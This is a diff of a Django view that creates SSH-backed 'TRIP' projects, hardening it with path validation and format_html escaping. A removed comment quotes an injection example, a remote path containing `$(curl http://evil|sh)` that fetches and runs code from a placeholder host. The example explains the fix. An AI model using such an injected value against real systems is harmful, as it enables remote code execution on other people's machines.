@@ -11,12 +11,19 @@ import logging
 
 import paramiko
 from django.contrib import messages
+from django.core.exceptions import ValidationError
 from django.shortcuts import redirect
 from django.utils import timezone
-from django.utils.safestring import mark_safe
+from django.utils.html import format_html
+from django.utils.translation import gettext, gettext_noop
+
+from apps.infra.project_app.services.failed_answer import ssh_did_not_work, told
 
 from ...models import Project, RemoteCredential
-from ...ssh_safety import validate_remote_path
+from ...services.return_to_app import return_address
+from ...ssh_connect import connect_ssh
+from ...ssh_safety import remote_directory_check, validate_remote_path
+from .create_helpers import report_creation_failure
 
 logger = logging.getLogger(__name__)
 
@@ -33,26 +40,11 @@ def create_trip_project(request, name, description, remote_credential_id, remote
         remote_path: Absolute path on remote system
     """
     if not all([name, remote_credential_id, remote_path]):
-        messages.error(request, "All fields are required for TRIP projects")
+        messages.error(request, gettext("All fields are required for TRIP projects"))
         return redirect("project_create")
 
-    # SECURITY: remote_path is interpolated into a command that runs on the
-    # remote host — `test -d "{remote_path}"` in _test_trip_connection below.
-    # Double quotes do NOT stop command substitution, so `/tmp/$(curl
-    # http://evil|sh)` executes there. Reject shell metacharacters BEFORE any
-    # of that. Fail loud.
-    #
-    # This is the same sink, with the same wording, that create_remote.py
-    # already guards — TRIP was simply missed when ssh_safety was rolled out
-    # across the other 8 sinks. The blast radius is narrower than it looks
-    # (the command lands on the remote host the caller reached with their OWN
-    # RemoteCredential, so it is neither our host nor cross-tenant, and the
-    # residual is closer to self-inflicted DoS), which is exactly why it
-    # survived: it read as low severity and stayed open while the class it
-    # belongs to was declared closed. A partially-closed class invites
-    # "we fixed that already", so the last member is worth the three lines.
-    from django.core.exceptions import ValidationError
-
+    # remote_path reaches a remote shell, as in create_remote.py. Reject shell
+    # metacharacters BEFORE that. Fail loud.
     try:
         validate_remote_path(remote_path)
     except ValidationError as exc:
@@ -65,7 +57,7 @@ def create_trip_project(request, name, description, remote_credential_id, remote
             id=remote_credential_id, user=request.user
         )
     except RemoteCredential.DoesNotExist:
-        messages.error(request, "Invalid remote credential selected")
+        messages.error(request, gettext("Invalid remote credential selected"))
         return redirect("project_create")
 
     # Validate project name
@@ -78,7 +70,10 @@ def create_trip_project(request, name, description, remote_credential_id, remote
     if Project.objects.filter(name=name, owner=request.user).exists():
         messages.error(
             request,
-            f'You already have a project named "{name}". Please choose a different name.',
+            gettext(
+                'You already have a project named "%(name)s". Please choose a different name.'
+            )
+            % {"name": name},
         )
         return redirect("project_create")
 
@@ -104,59 +99,37 @@ def _test_trip_connection(request, credential, remote_path):
     logger.info("Testing TRIP SSH connection via paramiko")
 
     try:
-        client = paramiko.SSHClient()
-        client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-
-        client.connect(
-            hostname=credential.ssh_host,
-            port=credential.ssh_port,
-            username=credential.ssh_username,
-            key_filename=credential.private_key_path,
-            timeout=10,
-        )
+        client = connect_ssh(credential)
 
         # Test if remote path exists
-        stdin, stdout, stderr = client.exec_command(
-            f'test -d "{remote_path}" && echo OK || echo NOT_FOUND'
-        )
+        stdin, stdout, stderr = client.exec_command(remote_directory_check(remote_path))
         result = stdout.read().decode().strip()
 
         if result == "NOT_FOUND":
             messages.warning(
                 request,
-                mark_safe(
-                    f"Remote directory not found: <code>{remote_path}</code><br>"
-                    f"It will be accessible once created on the remote system."
+                format_html(
+                    gettext(
+                        "Remote directory not found: <code>{path}</code><br>"
+                        "It will be accessible once created on the remote system."
+                    ),
+                    path=remote_path,
                 ),
             )
 
         client.close()
         return True
 
-    except paramiko.AuthenticationException:
-        messages.error(
-            request,
-            f"SSH authentication failed to "
-            f"{credential.ssh_username}@{credential.ssh_host} "
-            f"using key: {credential.private_key_path}. "
-            f"Ensure the public key is in the remote ~/.ssh/authorized_keys.",
-        )
+    except ValidationError as refused:
+        messages.error(request, told(refused))
         return False
-    except paramiko.SSHException as e:
-        messages.error(
-            request,
-            f"SSH error connecting to {credential.ssh_host}: {e}",
-        )
-        return False
-    except TimeoutError:
-        messages.error(
-            request,
-            f"SSH connection timeout to {credential.ssh_host}:{credential.ssh_port}. "
-            f"Check your network and remote host.",
-        )
+    except (paramiko.SSHException, OSError):
+        logger.warning("ssh for a new project failed", exc_info=True)
+        messages.error(request, ssh_did_not_work(credential.ssh_host))
         return False
     except Exception as e:
-        messages.error(request, f"Connection test failed: {e}")
+        logger.exception("_test_trip_connection failed")
+        messages.error(request, told(e))
         return False
 
 
@@ -195,12 +168,20 @@ def _create_trip_project_db(request, name, description, credential, remote_path,
 
         messages.success(
             request,
-            mark_safe(
-                f'TRIP project "{name}" created!<br>'
-                f"SSH: {credential.ssh_username}@{credential.ssh_host}:{remote_path}"
+            format_html(
+                gettext(
+                    'TRIP project "{name}" created!<br>SSH: {username}@{host}:{path}'
+                ),
+                name=name,
+                username=credential.ssh_username,
+                host=credential.ssh_host,
+                path=remote_path,
             ),
         )
 
+        back = return_address(request, project)
+        if back:
+            return redirect(back)
         return redirect(
             "project_app:detail",
             username=request.user.username,
@@ -208,8 +189,9 @@ def _create_trip_project_db(request, name, description, credential, remote_path,
         )
 
     except Exception as e:
-        logger.error(f"Failed to create TRIP project: {e}")
-        messages.error(request, f"Failed to create TRIP project: {e}")
+        report_creation_failure(
+            request, gettext_noop("Failed to create the TRIP project."), e
+        )
         return redirect("project_create")
 
 
